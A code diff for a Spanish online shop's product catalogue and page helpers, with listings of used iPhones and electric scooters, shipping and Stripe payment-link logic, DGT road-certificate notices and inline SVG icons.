+    desc:'Tenemos este iPhone 15 Pro Max de 256 GB en Titanio blanco, con su caja original y un aspecto muy cuidado: en las fotos no se aprecian golpes ni arañazos en el marco ni en la trasera. Te lo decimos claro: la batería está desgastada (la captura de Ajustes marca un 80 % de capacidad y 1090 ciclos) y la pantalla ha sido sustituida, así que te mandamos por WhatsApp el historial de piezas y el justificante de la reparación. Pantalla de 6,7" a 120 Hz, chip A17 Pro, teleobjetivo x5 y USB-C.',
+    incluye:'Caja original. No incluye cargador; el cable USB-C está por confirmar.',
+    specs:[['Pantalla','6,7" OLED Super Retina XDR, 120 Hz'], ['Chip','A17 Pro'], ['Cámaras traseras','48 Mpx + 12 Mpx ultra gran angular + 12 Mpx tele x5, LiDAR'], ['Cámara frontal','12 Mpx TrueDepth, Face ID'], ['Capacidad','256 GB'], ['Conector','USB-C (USB 3, hasta 10 Gb/s)'], ['Resistencia','IP68'], ['Conectividad','5G, Wi-Fi 6E, nano SIM + eSIM'], ['Peso','221 g']],
+    fotos:['fotos/iphone-4-3.jpg', 'fotos/iphone-4-1.jpg', 'fotos/iphone-4-2.jpg', 'fotos/iphone-4-4.jpg']},
+  {id:'kukirin-a1', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'KuKirin', modelo:'A1', color:'Negro y naranja con chasis plateado', hex:'#1c1c1c', autonomia:45, velocidad:45, potencia:800, peso:25.5, km:1142, dgt:true, precio:169.99, pago:'',
+    desc:'Te enseñamos este KuKirin A1, con el cuadro marcando 1.142 km: motor de 800 W, batería de 48 V 13 Ah, ruedas de 10" sin cámara y suspensión delante y detrás, así que va cómodo por calles bacheadas. Tiene frenos de disco en las dos ruedas, 3 modos de velocidad, pantalla en color, faro y encendido con llave. Por estética tiene arañazos en el guardabarros delantero y marcas de uso en la plataforma.',
+    incluye:'',
+    specs:[['Motor','800 W (1.000 W pico)'], ['Batería','48 V 13 Ah (624 Wh)'], ['Velocidad máx.','45 km/h, 3 modos'], ['Autonomía','42-45 km (30-35 km real)'], ['Peso','25,5 kg'], ['Carga máx.','120 kg'], ['Ruedas','10" sin cámara con taco'], ['Frenos','Disco 140 mm delante y detrás + E-ABS'], ['Suspensión','Delantera y trasera']],
+    fotos:['fotos/patinete-1-5.jpg', 'fotos/patinete-1-2.jpg', 'fotos/patinete-1-1.jpg', 'fotos/patinete-1-3.jpg', 'fotos/patinete-1-4.jpg']},
+  {id:'kukirin-g2-master', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'KuKirin', modelo:'G2 Master', color:'Negro con detalles naranjas', hex:'#1c1c1c', autonomia:70, velocidad:60, potencia:2000, peso:33.5, km:455, dgt:true, precio:205.99, pago:'',
+    desc:'Te presentamos un KuKirin G2 Master negro y naranja, con doble motor de 1000 W cada uno, batería de 52 V y 20,8 Ah, suspensión delantera y trasera, frenos de disco en las dos ruedas y neumáticos todoterreno de 10 pulgadas. Cuando lo fotografiamos, el cuadro marcaba 455 km. Por lo que se ve, está en buen estado: tiene marcas leves de uso y no se aprecian golpes.',
+    incluye:'',
+    specs:[['Motor','Doble, 2 x 1000 W nominales'], ['Batería','52 V 20,8 Ah (unos 1082 Wh)'], ['Velocidad máx. de fábrica','60 km/h (3 modos: 20/40/60)'], ['Autonomía declarada','Hasta 70 km'], ['Ruedas','10" neumáticas todoterreno'], ['Frenos','Disco delantero y trasero + freno electrónico'], ['Suspensión','Delantera y trasera'], ['Peso','33–33,5 kg (fabricante)'], ['Carga máxima','120 kg']],
+    fotos:['fotos/patinete-2-1.jpg', 'fotos/patinete-2-3.jpg', 'fotos/patinete-2-2.jpg']},
+  {id:'kukirin-g2', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'KuKirin', modelo:'G2', color:'Gris y negro con detalles naranjas', hex:'#5a5f66', autonomia:null, velocidad:null, potencia:null, peso:26, km:1143, dgt:true, precio:189.99, pago:'',
+    desc:'Te presentamos este KuKirin G2, con ruedas de 10 pulgadas sin cámara, suspensión de muelle delante y detrás y frenos de disco en las dos ruedas: muy cómodo para moverte por la ciudad y por adoquines. Viene con su caja original, el manual y el cargador original. Tiene las marcas normales de uso, como rozaduras leves en la pantalla y en el piloto trasero, y no le vemos golpes importantes. Si quieres, te mandamos fotos de la documentación de la DGT por WhatsApp antes de que decidas.',
+    incluye:'Caja original, manual de usuario y cargador original con enchufe europeo. Lleva una correa colgada del mástil.',
+    specs:[['Motor','800 W (libre) o 500 W (VMP), según versión'], ['Batería','48 V 15–15,6 Ah'], ['Velocidad máx.','45 km/h (libre) o 25 km/h (VMP)'], ['Autonomía declarada','Hasta 55 km (libre) o 65 km (VMP)'], ['Ruedas','10" sin cámara'], ['Frenos','Disco delantero y trasero + e-ABS'], ['Suspensión','Muelle delante y detrás'], ['Peso','Unos 25–26 kg'], ['Carga máxima','120 kg']],
+    fotos:['fotos/patinete-3-2.jpg', 'fotos/patinete-3-1.jpg', 'fotos/patinete-3-5.jpg', 'fotos/patinete-3-4.jpg']},
+  {id:'kukirin-g2-negro', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'KuKirin', modelo:'G2', color:'Negro con detalles rojos/naranjas', hex:'#1c1c1e', autonomia:null, velocidad:null, potencia:null, peso:null, km:null, dgt:true, precio:189.99, pago:'',
+    desc:'Tenemos un patinete eléctrico KuKirin G2 con ruedas todoterreno de 10 pulgadas, frenos de disco delante y detrás y suspensión en las dos ruedas, cómodo tanto en ciudad como en caminos. Lleva pantalla con modos de conducción y Bluetooth, un faro delantero grande, soporte para el móvil y cinta de transporte, y es plegable para guardarlo en casa o en el coche. Tiene marcas normales de uso en la plataforma y en el cuello, pero no se ven golpes importantes ni piezas rotas. Antes de que decidas, te confirmamos por WhatsApp la versión exacta y los kilómetros.',
+    incluye:'Cinta de transporte y soporte de móvil montados en el manillar. El cargador está por confirmar.',
+    specs:[['Motor','800 W (versión VMP: 500 W)'], ['Batería','48 V 15 Ah (~720 Wh)'], ['Velocidad máx.','45 km/h (VMP: 25 km/h)'], ['Autonomía declarada','Hasta 55 km (VMP: hasta 65 km)'], ['Ruedas','10" tubeless todoterreno'], ['Frenos','Disco delante y detrás + electrónico'], ['Suspensión','Delantera y trasera'], ['Carga máxima','120 kg'], ['Plegable','Sí']],
+    fotos:['fotos/patinete-4-2.jpg', 'fotos/patinete-4-6.jpg', 'fotos/patinete-4-3.jpg', 'fotos/patinete-4-4.jpg', 'fotos/patinete-4-5.jpg', 'fotos/patinete-4-1.jpg']},
+  {id:'ecoxtrem-m41-armored-one', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'Ecoxtrem', modelo:'M41 Armored One', color:'Naranja y negro', hex:'#F0871E', autonomia:60, velocidad:25, potencia:1000, peso:33, km:null, dgt:true, precio:199.99, pago:'',
+    desc:'Te presentamos el Ecoxtrem M41 Armored One en naranja, un patinete robusto con motor trasero de 1000 W, suspensión delante y detrás, frenos de disco hidráulicos y ruedas todoterreno de 11 pulgadas. El fabricante declara hasta 60 km de autonomía y lo limita a 25 km/h para circular por la calle, ya que el modelo está homologado como VMP. Tiene las marcas de un uso normal, con rozaduras en el lateral de la plataforma que se ven en las fotos, y viene con la bolsa rígida Ecoxtrem en la barra.',
+    incluye:'Bolsa rígida Ecoxtrem para la barra (visible en las fotos). Cargador, llaves o tarjetas NFC y documentación sin confirmar.',
+    specs:[['Motor','1000 W trasero'], ['Batería','48 V 18 Ah (según versión)'], ['Velocidad','25 km/h en vía pública'], ['Autonomía','Hasta 60 km (declarada)'], ['Ruedas','11" tubeless todoterreno'], ['Frenos','Disco hidráulico delante y detrás'], ['Suspensión','Delantera y trasera'], ['Peso','33 kg'], ['Carga máxima','120 kg']],
+    fotos:['fotos/patinete-5-2.jpg', 'fotos/patinete-5-1.jpg']},
+  {id:'ecoxtrem-m41-armored-dual', destacado:true, cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'EcoXtrem', modelo:'M41 Armored Dual', color:'Negro con detalles azules', hex:'#1c1c1e', autonomia:60, velocidad:25, potencia:1000, peso:40, km:281, dgt:true, precio:189.99, pago:'',
+    desc:'Este EcoXtrem M41 Armored de doble motor es un patinete robusto, con frenos hidráulicos NUTT de disco en las dos ruedas, suspensión delantera y trasera con amortiguadores de muelle y ruedas anchas de 11 pulgadas. El cuadro marca 281 km y en las fotos funcionan la luz delantera, las tiras LED laterales y la luz trasera. Tiene marcas de uso en la barra de dirección y rozaduras en los contrapesos azules del manillar, nada que se vea que afecte al funcionamiento. Si quieres más fotos o detalles, te los mandamos por WhatsApp sin compromiso.',
+    incluye:'Tarjeta-llave EcoXtrem (la única que se ve en las fotos; falta confirmar el cargador)',
+    specs:[['Motor','Doble, 2 x 500 W nominales'], ['Batería','60 V 20 Ah (Dual) o 24 Ah (LR), por confirmar'], ['Velocidad','25 km/h (limitada)'], ['Autonomía','Hasta 60 km (85 km versión LR)'], ['Ruedas','11 pulgadas, anchas'], ['Frenos','Hidráulicos de disco NUTT delante y detrás'], ['Suspensión','Delantera y trasera, de muelle'], ['Peso','Unos 40 kg'], ['Carga máxima','120 kg']],
+    fotos:['fotos/patinete-6-1.jpg', 'fotos/patinete-6-10.jpg', 'fotos/patinete-6-9.jpg', 'fotos/patinete-6-2.jpg', 'fotos/patinete-6-8.jpg', 'fotos/patinete-6-4.jpg', 'fotos/patinete-6-7.jpg', 'fotos/patinete-6-6.jpg']},
+  {id:'ecoxtrem-m41-tank-ultimate', destacado:true, cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'EcoXtrem', modelo:'M41 Tank Ultimate', color:'Negro (guardabarros con textura de carbono)', hex:'#1c1c1e', autonomia:50, velocidad:25, potencia:600, peso:32, km:null, dgt:true, precio:179.99, pago:'',
+    desc:'Tenemos un EcoXtrem M41 Tank Ultimate, la versión certificada por la DGT (A1143), con suspensión delantera y trasera, ruedas todoterreno, frenos de disco en las dos ruedas y pantalla en color. Monta batería de 48 V y 16 Ah, con una autonomía declarada por el fabricante de 35 a 50 km según peso y terreno, y trae luz delantera, piloto de freno, intermitentes, timbre, caballete y la bolsa rígida EcoXtrem del mástil. Tiene las marcas normales del uso, como roces en la llanta delantera y los puños gastados, y te lo contamos tal cual.',
+    incluye:'Bolsa rígida EcoXtrem en el mástil; cargador por confirmar (aparece uno en una foto, sin verificar que sea el original)',
+    specs:[['Motor','1 motor, 600 W nominales (orientativo)'], ['Batería','48 V 16 Ah (~768 Wh)'], ['Velocidad máx.','25 km/h (limitada DGT)'], ['Autonomía declarada','35-50 km'], ['Ruedas','10" todoterreno'], ['Frenos','Disco delante y detrás'], ['Suspensión','Doble, delantera y trasera'], ['Peso','28-32 kg según fuente'], ['Carga máx.','100 kg']],
+    fotos:['fotos/patinete-7-3.jpg', 'fotos/patinete-7-1.jpg', 'fotos/patinete-7-2.jpg']},
+  {id:'ecoxtrem-m41-armored-one-vinilo', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'Ecoxtrem', modelo:'M41 Armored One', color:'Negro con vinilo gris y blanco (Red Bull/KTM, no de fábrica)', hex:'#1c1c1e', autonomia:60, velocidad:25, potencia:1000, peso:33, km:1304, dgt:true, precio:209.99, pago:'',
+    desc:'Ecoxtrem M41 Armored One, un modelo con certificado DGT como VMP (25 km/h en vía pública), motor trasero de 1.000 W, ruedas de 11", frenos de disco hidráulicos y doble suspensión con muelles, así que es muy cómodo y estable en ciudad. Lleva luces delante, detrás y en los laterales de la plataforma, mando con intermitentes y claxon, patilla y protectores de eje, y una decoración en vinilo Red Bull/KTM que no es de fábrica. El cuadro marca 1.304 km y tiene las marcas de uso normales en la plataforma y el vinilo, sin golpes ni piezas rotas a la vista.',
+    incluye:'Cargador Ecoxtrem (compatibilidad a confirmar), manual Armored One, dos piezas con logo Ecoxtrem (posibles tarjetas NFC, sin confirmar) y bolsa rígida de manillar Ecoxtrem',
+    specs:[['Motor','1.000 W trasero'], ['Batería','48 V 18 Ah (One) o 52 V 20 Ah (One Pro), a confirmar'], ['Velocidad','25 km/h (VMP)'], ['Autonomía','hasta 60 km (fabricante)'], ['Ruedas','11"'], ['Frenos','Disco hidráulicos'], ['Suspensión','Delantera y trasera'], ['Peso','33 kg'], ['Carga máx.','120 kg']],
+    fotos:['fotos/patinete-8-2.jpg', 'fotos/patinete-8-7.jpg', 'fotos/patinete-8-3.jpg', 'fotos/patinete-8-8.jpg', 'fotos/patinete-8-5.jpg', 'fotos/patinete-8-1.jpg', 'fotos/patinete-8-4.jpg', 'fotos/patinete-8-6.jpg']},
+  {id:'ecoxtrem-m41-armored-blanco', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'Ecoxtrem', modelo:'M41 Armored', color:'Blanco con detalles negros (amortiguador de dirección morado)', hex:'#E6E8EA', autonomia:60, velocidad:null, potencia:1000, peso:40, km:null, dgt:true, precio:209.99, pago:'',
+    desc:'Ecoxtrem M41 Armored en blanco, uno de los patinetes más robustos de la marca: ruedas anchas de 11 pulgadas, suspensión delantera y trasera, frenos hidráulicos de disco NUTT en las dos ruedas y batería de 60 V. Lleva montado un amortiguador de dirección como accesorio extra, y en las fotos se ven encendidos el faro LED y la pantalla. Tiene marcas normales de uso, con algo de suciedad y pequeñas marcas en el lateral de la plataforma, sin golpes importantes a la vista. Si quieres más fotos o detalles, te los mandamos por WhatsApp.',
+    incluye:'',
+    specs:[['Motor','Doble motor, 2 x 500 W nominales'], ['Batería','Litio 60 V (20 Ah o 24 Ah según versión, por confirmar)'], ['Autonomía declarada','Hasta 60 km (versión 20 Ah)'], ['Ruedas','11" neumáticas anchas'], ['Frenos','Hidráulicos de disco NUTT delante y detrás'], ['Suspensión','Delantera y trasera por muelle'], ['Peso','Aprox. 40 kg'], ['Carga máxima','120 kg'], ['Homologación','Certificado DGT según fabricante']],
+    fotos:['fotos/patinete-9-1.jpg', 'fotos/patinete-9-2.jpg', 'fotos/patinete-9-6.jpg', 'fotos/patinete-9-5.jpg', 'fotos/patinete-9-3.jpg', 'fotos/patinete-9-4.jpg']},
+  {id:'ecoxtrem-m41-negro-mate', cat:'patinete', tipo:'segunda', estado:'Bueno', marca:'EcoXtrem', modelo:'M41', color:'Negro mate', hex:'#1c1c1e', autonomia:null, velocidad:null, potencia:null, peso:null, km:null, dgt:true, precio:189.99, pago:'',
+    desc:'Tenemos este EcoXtrem M41 en negro mate, un patinete de estilo todoterreno con ruedas de 10 pulgadas, suspensión de basculante delante y detrás, amortiguador de muelle trasero y frenos de disco en las dos ruedas. Lleva reposapiés trasero, faro en el mástil, luz trasera con portamatrícula, pata de cabra y ruedas neumáticas con buen dibujo, y se pliega por el mástil para guardarlo o meterlo en el coche. En las fotos no se ven golpes en la estructura, aunque la plataforma pide una buena limpieza.',
+    incluye:'',
+    specs:[['Ruedas','Neumáticas de unas 10" (mixtas asfalto/campo)'], ['Frenos','Disco delantero y trasero'], ['Suspensión','Basculante doble, muelle trasero'], ['Plegado','Mástil único con cierre en el cuello'], ['Luces','Faro en mástil, luz trasera de matrícula'], ['Reposapiés','Trasero inclinado'], ['Pata de cabra','Sí']],
+    fotos:['fotos/patinete-10-1.jpg', 'fotos/patinete-10-2.jpg']},
+  // ----- Accesorios: son DE EJEMPLO y están ocultos (oculto:true). Pon los tuyos de verdad y quita oculto:true -----
+  {id:'acc-funda', oculto:true, cat:'accesorio', tipo:'nuevo', estado:'Nuevo', nombre:'Funda transparente con imanes', desc:'Para iPhone 13 a 16', icono:'funda', precio:19.9, pago:'', fotos:[]},
+  {id:'acc-cargador', oculto:true, cat:'accesorio', tipo:'nuevo', estado:'Nuevo', nombre:'Cargador USB-C 20 W', desc:'Carga rápida, con cable de 1 m', icono:'cargador', precio:24.9, pago:'', fotos:[]},
+  {id:'acc-casco', oculto:true, cat:'accesorio', tipo:'nuevo', estado:'Nuevo', nombre:'Casco urbano con luz', desc:'Talla M/L, luz trasera recargable', icono:'casco', precio:39.9, pago:'', fotos:[]},
+  {id:'acc-candado', oculto:true, cat:'accesorio', tipo:'nuevo', estado:'Nuevo', nombre:'Candado plegable', desc:'Para patinete o bici, 85 cm', icono:'candado', precio:29.9, pago:'', fotos:[]}
+].filter(p => !p.oculto);
+
+/* QUÉ SIGNIFICA CADA ESTADO. Se enseña en la ficha de cada iPhone y patinete, debajo de la escala de estado.
+   IMPORTANTE: revisa que estas frases describen cómo clasificas TÚ los productos y cámbialas si no.
+   No prometas más de lo que puedas enseñar en fotos. */
+const ESTADO_TXT = {
+  'Nuevo': 'Sin estrenar.',
+  'Como nuevo': 'Muy pocas señales de uso. Si quieres verlo mejor antes de pagar, pídenos más fotos por WhatsApp.',
+  'Aceptable': 'Marcas de uso visibles. Te mandamos fotos por WhatsApp antes de pagar.'
+};
+/* ===================================================================== */
+
+const $ = s => document.querySelector(s);
+const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const eur = n => n.toLocaleString('es-ES', {minimumFractionDigits: n % 1 ? 2 : 0, maximumFractionDigits: 2}) + ' €';   // espacio fijo: el € nunca se separa del número
+const wa = t => 'https://wa.me/' + CONFIG.whatsapp + '?text=' + encodeURIComponent(t);
+/* etiqueta de cada tipo; tipo:'segunda' no lleva etiqueta (no se enseña en la web) */
+const TIPO = {nuevo:'Nuevo', reacondicionado:'Reacondicionado', segunda:''};
+const tagTipo = p => TIPO[p.tipo] ? `<span class="tag ${p.tipo}">${TIPO[p.tipo]}</span>` : '';
+/* la sección «Accesorios» solo aparece cuando hay alguno a la venta (ahora mismo los de ejemplo están ocultos) */
+const HAY_ACC = PRODUCTOS.some(p => p.cat === 'accesorio');
+const CAT = HAY_ACC ? {iphone:'iPhones', patinete:'Patinetes eléctricos', accesorio:'Accesorios'} : {iphone:'iPhones', patinete:'Patinetes eléctricos'};
+const titulo = p => p.cat === 'iphone' ? p.modelo + ' ' + p.cap : p.cat === 'patinete' ? ['Patinete', p.marca, p.modelo].filter(Boolean).join(' ') : p.nombre;
+const num = v => typeof v === 'number' && isFinite(v);
+const sub = p => p.cat === 'iphone' ? [p.color, num(p.bateria) ? 'Batería ' + p.bateria + ' %' : ''].filter(Boolean).join(' · ')
+  : p.cat === 'patinete' ? [String(p.color || '').replace(/\s*\([^)]*\)/g, ''), num(p.autonomia) ? p.autonomia + ' km de autonomía' : '', num(p.potencia) ? p.potencia + ' W' : '', num(p.km) ? p.km + ' km hechos' : ''].filter(Boolean).join(' · ')
+  : p.desc;
+const garantia = p => p.tipo === 'nuevo' ? '3 años de garantía' : 'Garantía ' + CONFIG.garantiaUsados + ' + ' + CONFIG.garantiaPropia + ' propia';
+/* orden de las categorías en toda la web: primero los patinetes */
+const ORDEN_CAT = {patinete: 0, iphone: 1, accesorio: 2};
+const porCategoria = (a, b) => (ORDEN_CAT[a.cat] ?? 9) - (ORDEN_CAT[b.cat] ?? 9);
+/* orden «Recomendados»: patinetes primero; dentro de cada grupo, los destacados y luego los patinetes con certificado DGT */
+const rangoDGT = p => p.cat === 'patinete' && p.dgt === false ? 1 : 0;
+const recomendados = (a, b) => porCategoria(a, b) || (b.destacado ? 1 : 0) - (a.destacado ? 1 : 0) || rangoDGT(a) - rangoDGT(b);
+const nombreModelo = p => p.cat === 'iphone' ? p.modelo : p.cat === 'patinete' ? [p.marca, p.modelo].filter(Boolean).join(' ') : null;
+
+/* ---------- certificado DGT de los patinetes: true = sí, false = no ---------- */
+const dgtEstado = p => p.dgt === false ? 'no' : 'si';
+const DGT_PILL = {si: 'Certificado DGT', no: 'Sin certificado DGT'};
+const DGT_FILA = {si: 'Sí, con certificado de circulación', no: 'No: solo para uso en recintos privados'};
+/* en tarjetas: texto completo y, en móviles muy estrechos, uno corto (el completo lo sigue leyendo el lector de pantalla) */
+const dgtChip = p => { if (p.cat !== 'patinete') return ''; const e = dgtEstado(p);
+  return `<span class="dgtc ${{si: 'ok', no: 'no'}[e]}"><span class="dl">${{si: 'Certificado DGT', no: 'Sin certificado DGT'}[e]}</span><span class="ds" aria-hidden="true">${{si: 'Con DGT', no: 'Sin DGT'}[e]}</span></span>`; };
+function avisoDGT(p) {
+  if (p.cat !== 'patinete') return '';
+  if (dgtEstado(p) === 'no') return `<div class="note warn"><b>Sin certificado de la DGT:</b> no lo vendemos para circular por la vía pública. Desde el 22 de enero de 2027 ningún patinete sin certificado podrá circular por calles ni carriles bici. Es para usarlo en recintos privados. Si lo quieres para moverte por la ciudad, pregúntanos por uno certificado.</div>`;
+  return `<div class="note"><b>Antes de circular:</b> los patinetes deben inscribirse en el registro de la DGT y llevar seguro obligatorio. Si tienes dudas, te explicamos los pasos.</div>`;
+}
+
+/* ---------- pagos ---------- */
+const pagoTxt = () => 'tarjeta';
+/* enlace de Stripe listo para usar (solo https), con el código del producto y Stripe en español; '' si no vale */
+function enlaceStripe(url, id) {
+  const base = String(url || '').trim();
+  if (!base) return '';
+  try {
+    const u = new URL(base);
+    if (u.protocol !== 'https:') return '';
+    u.searchParams.set('client_reference_id', id);   // así ves en Stripe qué producto se ha pagado
+    u.searchParams.set('locale', 'es');
+    return u.href;
+  } catch (e) { return ''; }
+}
+/* cómo se paga este producto: 'stripe' (enlace de pago de Stripe: se cobra de verdad)
+   o 'tarjeta' (campos de tarjeta en la página, con formato y comprobación, pero sin banco: no cobran nada) */
+const modoPago = p => enlaceStripe(p.pago, p.id) ? 'stripe' : 'tarjeta';
+
+/* ---------- envío a domicilio (la única forma de entrega) ---------- */
+const cts = n => Math.round(n * 100);   // las cuentas se hacen en céntimos para evitar errores de redondeo
+/* coste del envío en céntimos: los patinetes siempre pagan envioPatinete; iPhones y accesorios, envio (gratis desde envioGratisDesde) */
+const envioC = p => p.cat === 'patinete' ? cts(Number(CONFIG.envioPatinete) || 0)
+  : cts(p.precio) >= cts(CONFIG.envioGratisDesde) ? 0 : cts(CONFIG.envio);
+const envioTxt = p => envioC(p) ? eur(envioC(p) / 100) : 'Gratis';
+const totalTxt = p => eur((cts(p.precio) + envioC(p)) / 100);
+const plazo = p => String((p.cat === 'patinete' ? CONFIG.plazoEnvioPatinete : CONFIG.plazoEnvio) || '');
+const envioDetalle = p => (p.cat === 'patinete' ? '' : 'Gratis desde ' + eur(CONFIG.envioGratisDesde) + '. ') + 'Solo península.' + (plazo(p) ? ' Plazo orientativo: ' + plazo(p) + ' desde el pago.' : '');
+
+/* ---------- iconos ---------- */
+const I = (d, s = 20, w = 2) => `<svg width="${s}" height="${s}" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="${w}" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">${d}</svg>`;
+const ok = I('<path d="m5 12 4.5 4.5L19 7"/>', 20, 2.4);
+const icShield = s => I('<path d="M12 3 4 6v6c0 4.5 3.4 8 8 9 4.6-1 8-4.5 8-9V6z"/><path d="m8.5 12 2.5 2.5 4.5-5"/>', s);
+const icSearch = s => I('<circle cx="11" cy="11" r="7"/><path d="m20 20-4-4M8 11h6M11 8v6"/>', s);
+const icChat = s => I('<path d="M4 5h16v11H8l-4 4z"/><path d="M8 10h8M8 13h5"/>', s);
+const icTruck = s => I('<path d="M3 6h11v10H3zM14 10h4l3 3v3h-7"/><circle cx="7" cy="17.5" r="1.8"/><circle cx="17.5" cy="17.5" r="1.8"/>', s);
+const icPhone = s => I('<path d="M5 4h4l2 5-2.5 1.5a11 11 0 0 0 5 5L15 13l5 2v4a2 2 0 0 1-2 2A16 16 0 0 1 3 6a2 2 0 0 1 2-2"/>', s);
+const icMail = s => I('<rect x="3" y="5" width="18" height="14" rx="2"/><path d="m3 7 9 6 9-6"/>', s);
+const icBolt = s => I('<path d="M13 2 4 14h7l-1 8 9-12h-7z"/>', s);
+const icCard = s => I('<rect x="3" y="5.5" width="18" height="13" rx="2.5"/><path d="M3 10h18M7 15h4"/>', s);
+const icLupa = s => I('<circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/>', s);
+const NB = 'target="_blank" rel="noopener"';
+const waIco = s => `<svg width="${s}" height="${s}" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M12 2a10 10 0 0 0-8.6 15.1L2 22l5-1.3A10 10 0 1 0 12 2zm0 18.2c-1.5 0-3-.4-4.3-1.2l-.3-.2-3 .8.8-2.9-.2-.3A8.2 8.2 0 1 1 12 20.2zm4.5-6.1c-.2-.1-1.5-.7-1.7-.8-.2-.1-.4-.1-.6.1l-.8 1c-.1.2-.3.2-.5.1a6.7 6.7 0 0 1-3.3-2.9c-.2-.4.2-.4.7-1.3.1-.2 0-.3 0-.4l-.8-1.8c-.2-.5-.4-.4-.6-.4h-.5a1 1 0 0 0-.7.3 3 3 0 0 0-.9 2.2 5.2 5.2 0 0 0 1.1 2.7 11.9 11.9 0 0 0 4.6 4c1.7.7 2.3.8 3.2.7.5-.1 1.5-.6 1.7-1.2.2-.6.2-1.1.2-1.2-.1-.1-.3-.2-.5-.3z"/></svg>`;
+
+/* ---------- dibujos (se sustituyen solos cuando hay fotos reales) ---------- */
+/* iPhone (lienzo 200x200): de frente y de espaldas, con brillo y reflejo violeta en el suelo. Los modelos Pro llevan triple cámara. */
+const lens = (x, y) => `<circle cx="${x}" cy="${y}" r="5.6" fill="#101216" stroke="rgba(255,255,255,.38)" stroke-width="1"/><circle cx="${x}" cy="${y}" r="2.3" fill="#2d3b5e"/><circle cx="${x - 1.2}" cy="${y - 1.2}" r=".8" fill="rgba(255,255,255,.7)"/>`;
+const phone = (h, pro) => `<ellipse cx="102" cy="187" rx="66" ry="7" fill="url(#gShadow)"/>
+  <rect x="44" y="18" width="68" height="154" rx="17" fill="#0a0910" stroke="#40365a" stroke-width="1.5"/>
+  <rect x="48.5" y="22.5" width="59" height="145" rx="13" fill="url(#gScreen)"/>
+  <path d="M48.5 108q30-28 59-8v54.5a13 13 0 0 1-13 13h-33a13 13 0 0 1-13-13z" fill="rgba(18,5,46,.5)"/>
+  <rect x="67" y="28" width="21" height="6.5" rx="3.25" fill="#050408"/>
+  <rect x="56" y="46" width="22" height="7" rx="3.5" fill="rgba(255,255,255,.85)"/><rect x="56" y="57" width="34" height="4" rx="2" fill="rgba(255,255,255,.4)"/>
+  <rect x="56" y="134" width="13" height="13" rx="4" fill="rgba(255,255,255,.22)"/><rect x="73" y="134" width="13" height="13" rx="4" fill="rgba(255,255,255,.22)"/><rect x="90" y="134" width="13" height="13" rx="4" fill="rgba(255,255,255,.22)"/>
+  <rect x="88" y="30" width="68" height="154" rx="17" fill="${h}"/>
+  <rect x="88" y="30" width="68" height="154" rx="17" fill="url(#gGloss)" stroke="rgba(255,255,255,.24)" stroke-width="1"/>
+  <rect x="95" y="37" width="${pro ? 34 : 30}" height="${pro ? 34 : 30}" rx="10" fill="rgba(0,0,0,.16)" stroke="rgba(255,255,255,.3)" stroke-width=".8"/>
+  ${pro ? lens(103, 46) + lens(103, 62) + lens(120, 54) + '<circle cx="120" cy="42.5" r="2.2" fill="#fff4c8"/><circle cx="120" cy="65.5" r="1.8" fill="#15181c"/>' : lens(103, 45) + lens(103, 59) + '<circle cx="117" cy="45" r="2" fill="#fff4c8"/>'}`;
+/* patinete (lienzo 200x200) */
+const scooter = h => `<ellipse cx="96" cy="181" rx="88" ry="6" fill="url(#gShadow)"/>
+  <path d="M150 162 133 44" stroke="${h}" stroke-width="7" stroke-linecap="round"/>
+  <path d="M147.5 158 131.5 46" stroke="rgba(255,255,255,.3)" stroke-width="1.6" stroke-linecap="round"/>
+  <path d="M117 42h31" stroke="#ddd5ee" stroke-width="6" stroke-linecap="round"/>
+  <path d="M117 42h7M141 42h7" stroke="#1d1829" stroke-width="6.5" stroke-linecap="round"/>
+  <rect x="127" y="50" width="13" height="7" rx="2.5" fill="#15111f" stroke="#b98cff" stroke-width="1.2"/>
+  <circle cx="140" cy="76" r="4" fill="#fff6d6"/><circle cx="140" cy="76" r="9" fill="#fff6d6" opacity=".15"/>
+  <path d="M34 152h112" stroke="${h}" stroke-width="12" stroke-linecap="round"/>
+  <path d="M38 157h104" stroke="rgba(0,0,0,.35)" stroke-width="3" stroke-linecap="round"/>
+  <path d="M48 150.5h84" stroke="#cfaeff" stroke-width="1.8" stroke-linecap="round"/>
+  <path d="M18 150q12-22 36-10" stroke="#ddd5ee" stroke-width="4" fill="none" stroke-linecap="round"/>
+  <circle cx="38" cy="161" r="18" fill="#0a0910" stroke="#2d2541" stroke-width="4"/><circle cx="38" cy="161" r="12.5" fill="none" stroke="#8f3dff" stroke-width="2"/><circle cx="38" cy="161" r="5" fill="#aaa3bb"/>
+  <circle cx="152" cy="161" r="18" fill="#0a0910" stroke="#2d2541" stroke-width="4"/><circle cx="152" cy="161" r="12.5" fill="none" stroke="#8f3dff" stroke-width="2"/><circle cx="152" cy="161" r="5" fill="#aaa3bb"/>`;
+const esPro = p => /Pro/.test(p.modelo || '');
+const ACC = {
+  funda: `<rect x="30" y="12" width="40" height="78" rx="11" fill="rgba(255,255,255,.1)" stroke="#cfc8dc" stroke-width="2"/><rect x="35" y="17" width="18" height="18" rx="5" fill="none" stroke="#cfc8dc" stroke-width="2"/><circle cx="50" cy="56" r="13" fill="none" stroke="#a866ff" stroke-width="2.5" stroke-dasharray="4 3"/>`,
+  cargador: `<rect x="30" y="20" width="40" height="40" rx="8" fill="#f1edf8" stroke="#d8d0ea" stroke-width="2.5"/><rect x="45" y="50" width="10" height="5" rx="1.5" fill="#1b1726"/><path d="M40 20v-8M60 20v-8" stroke="#d8d0ea" stroke-width="4" stroke-linecap="round"/><path d="M50 55c0 14-14 12-14 26" stroke="#d8d0ea" stroke-width="3" fill="none" stroke-linecap="round"/><path d="m52 30-6 9h6l-2 8 7-10h-6z" fill="#8f3dff"/>`,
